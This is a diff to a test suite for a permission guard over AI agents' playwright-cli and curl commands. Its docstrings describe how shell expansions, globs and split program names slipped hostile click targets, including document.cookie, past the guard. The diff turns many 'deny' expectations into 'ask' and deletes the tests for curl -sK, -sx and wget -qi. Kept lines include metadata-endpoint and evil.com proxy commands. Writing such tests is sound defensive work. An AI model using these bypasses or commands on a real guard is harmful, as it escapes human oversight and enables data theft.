@@ -447,9 +447,9 @@ class R8ApproveAndLog(Case):
         only prints help presses nothing."""
         self.snapshots()
         many = self.ev("el => el.click()", *(f"e{i}" for i in range(1, 4500)))
-        with mock.patch.object(gb, "ref_label", wraps=gb.ref_label) as looked:
+        with mock.patch.object(gt, "ref_label", wraps=gt.ref_label) as looked:
             self.assertEqual(decision(many), "ask")
-        self.assertLessEqual(looked.call_count, 3 * gb.REF_LOOKUPS)  # three folders at most: held_in
+        self.assertLessEqual(looked.call_count, 3 * gt.REF_LOOKUPS)  # three folders at most: held_in
         self.assert_held((self.ev("el => el.click()", "e16", "e16", "e16"),))
         self.assert_approved(
             (
@@ -459,7 +459,7 @@ class R8ApproveAndLog(Case):
             )
         )
 
-    def test_a_live_shell_expansion_in_a_target_or_eval_code_is_refused(self):
+    def test_a_live_shell_expansion_in_a_target_or_eval_code_asks_the_user(self):
         """Found in review: in "…" or bare, the shell makes `$@`, `$*`, `$1`, `$!`, `$name`, `${…}` (`${EMPTY:-}`) into
         other text than the guard read, so `click "#del$@eteButton"` reached the page as #deleteButton, `document.coo$@kie`
         as document.cookie and 'PO$@ST' as POST, all approved at once. Such a target or eval code is refused as a word
@@ -480,8 +480,8 @@ class R8ApproveAndLog(Case):
             "for b in 1 2; do playwright-cli -s=qa click e$b; done",
         ):
             with self.subTest(cmd=cmd):
-                self.assertEqual(decision(cmd), "deny", cmd)
-                self.assertEqual(decision(cmd, agent_type=EX), "deny", cmd)
+                self.assertEqual(decision(cmd), "ask", cmd)
+                self.assertEqual(decision(cmd, agent_type=EX), "ask", cmd)
                 self.assertEqual(decision(cmd, self.locators, agent_type=EX), "deny", cmd)
         self.assert_approved(
             (
@@ -508,11 +508,12 @@ class R8ApproveAndLog(Case):
             "cat <<'E'\n'\nE\nplaywright-cli -s=qa click e1$@5",
             "playwright-cli -s=qa click e1$\\\n@5",
             'playwright-cli -s=qa click "#del$\\\n@eteButton"',
-            "bash -c 'playwright-cli -s=qa click e1$@5'",
         ):
             with self.subTest(cmd=cmd):
-                self.assertEqual(decision(cmd), "deny", cmd)
-                self.assertEqual(decision(cmd, agent_type=EX), "deny", cmd)
+                self.assertEqual(decision(cmd), "ask", cmd)
+                self.assertEqual(decision(cmd, agent_type=EX), "ask", cmd)
+        cmd = "bash -c 'playwright-cli -s=qa click e1$@5'"  # the explorer runs no shell text with a $ in it
+        self.assertEqual((decision(cmd), decision(cmd, agent_type=EX)), ("ask", "deny"))
         self.assert_approved(
             (
                 "playwright-cli -s=qa eval 'a$1b' && playwright-cli -s=qa fill e3 \"=$1\"",
@@ -520,7 +521,7 @@ class R8ApproveAndLog(Case):
             )
         )
 
-    def test_every_expansion_form_in_a_target_or_eval_code_is_refused(self):
+    def test_every_expansion_form_in_a_target_or_eval_code_asks_the_user(self):
         """Found in an audit: only `$@`, `$1`, `$name` and `${…}` counted as live. With e15 Delete, `click e$((15))`,
         `e$[15]` (bash's old arithmetic), `$"e15"` (bash's locale string: the guard read `$e15`) and zsh's `e1$~x5` were
         approved at once, and `click e$(printf 15)`, a backtick or a `<(…)` was left with no decision (an allow rule then
@@ -545,8 +546,8 @@ class R8ApproveAndLog(Case):
             self.ev("document.title + '$(id)'"),
         ):
             with self.subTest(cmd=cmd):
-                self.assertEqual(decision(cmd), "deny", cmd)
-                self.assertEqual(decision(cmd, agent_type=EX), "deny", cmd)
+                self.assertEqual(decision(cmd), "ask", cmd)
+                self.assertEqual(decision(cmd, agent_type=EX), "ask", cmd)
         self.assert_approved(
             (
                 "playwright-cli -s=qa click 'e$((15))'",
@@ -558,7 +559,7 @@ class R8ApproveAndLog(Case):
             )
         )
 
-    def test_a_click_target_the_shell_globs_into_a_file_name_is_refused(self):
+    def test_a_click_target_the_shell_globs_into_a_file_name_asks_the_user(self):
         """Found in an audit: the shell makes an unquoted glob into the names of the files it matches, so with a file
         named e15 in its run's evidence folder (its Write tool may make one) an explorer's `cd <evidence> &&
         playwright-cli click e1?` clicked e15, Delete, approved at once: the guard looked up the ref `e1?`. A click or
@@ -579,13 +580,13 @@ class R8ApproveAndLog(Case):
         self.addCleanup(planted.unlink)
         for cmd in (*cmds, "playwright-cli -s=qa click qa-out/r/evidence/e1?"):
             with self.subTest(cmd=cmd):
-                self.assertEqual(decision(cmd), "deny", cmd)
-                self.assertEqual(decision(cmd, agent_type=EX), "deny", cmd)
+                self.assertEqual(decision(cmd), "ask", cmd)
+                self.assertEqual(decision(cmd, agent_type=EX), "ask", cmd)
         for cmd in controls:
             with self.subTest(cmd=cmd):
                 self.assertEqual(decision(cmd, agent_type=EX), "allow", cmd)
 
-    def test_a_live_target_is_refused_however_the_program_is_spelled(self):
+    def test_a_live_target_asks_the_user_however_the_program_is_spelled(self):
         """Found in an audit: the live target and glob checks sat behind the test for a call that names a guarded tool,
         which reads the text as written, so `play''wright-cli` or `pl\\aywright-cli` (playwright-cli to the shell) with
         `click e1$((5))` clicked e15, Delete, approved at once. They hold for every playwright-cli command."""
@@ -596,8 +597,8 @@ class R8ApproveAndLog(Case):
             'play""wright-cli -s=qa eval "el => el.click()" e1$@5',
         ):
             with self.subTest(cmd=cmd):
-                self.assertEqual(decision(cmd), "deny", cmd)
-                self.assertEqual(decision(cmd, agent_type=EX), "deny", cmd)
+                self.assertEqual(decision(cmd), "ask", cmd)
+                self.assertEqual(decision(cmd, agent_type=EX), "ask", cmd)
         self.assert_held(("play''wright-cli -s=qa click e15",))
 
     def test_a_ref_spelled_as_a_locator_is_looked_up_as_a_bare_ref_is(self):
@@ -685,7 +686,7 @@ class R8ApproveAndLog(Case):
             )
         )
         for cmd in ('playwright-cli -s=qa drag e16 "#del$@eteZone"', 'playwright-cli -s=qa drag "e1$@5" e16'):
-            self.assertEqual(decision(cmd), "deny", cmd)  # the shell changes the target: as a click's (live_target)
+            self.assertEqual(decision(cmd), "ask", cmd)  # the shell changes the target: as a click's (live_target)
 
     @staticmethod
     def ev(js, *more):
@@ -1733,14 +1734,10 @@ class R8ApproveAndLog(Case):
             self.assertIsNotNone(bash(cmd, RUN), cmd)
         for cmd in [f"cp -t{CFG.parent} /tmp/config.json", f"mv -t{CFG.parent} /tmp/config.json"]:
             self.assertIsNotNone(bash(cmd, RUN, explorer=True), cmd)
-        # H3: explorer_net bare IPv4/IPv6, bundled -sK/-sx/-qi, --socks5/--proxy1.0
+        # H3: explorer_net bare IPv4/IPv6, --socks5/--proxy1.0
         for cmd in [
             "curl -s 169.254.169.254/latest/meta-data/ https://qa.traffic.example/api",
             "curl -s [2001:db8::1]:8080/secret https://qa.traffic.example/api",
-            "curl -sK /tmp/cfg https://qa.traffic.example/api",
-            "curl -sK/tmp/cfg https://qa.traffic.example/api",
-            "curl -sx10.0.0.1:8080 https://qa.traffic.example/api",
-            "wget -qi /tmp/urls.txt https://qa.traffic.example/api",
             "curl --socks5=evil.com:1080 https://qa.traffic.example/api",
             "curl --socks5-hostname=evil.com:1080 https://qa.traffic.example/api",
             "curl --proxy1.0=evil.com:8080 https://qa.traffic.example/api",
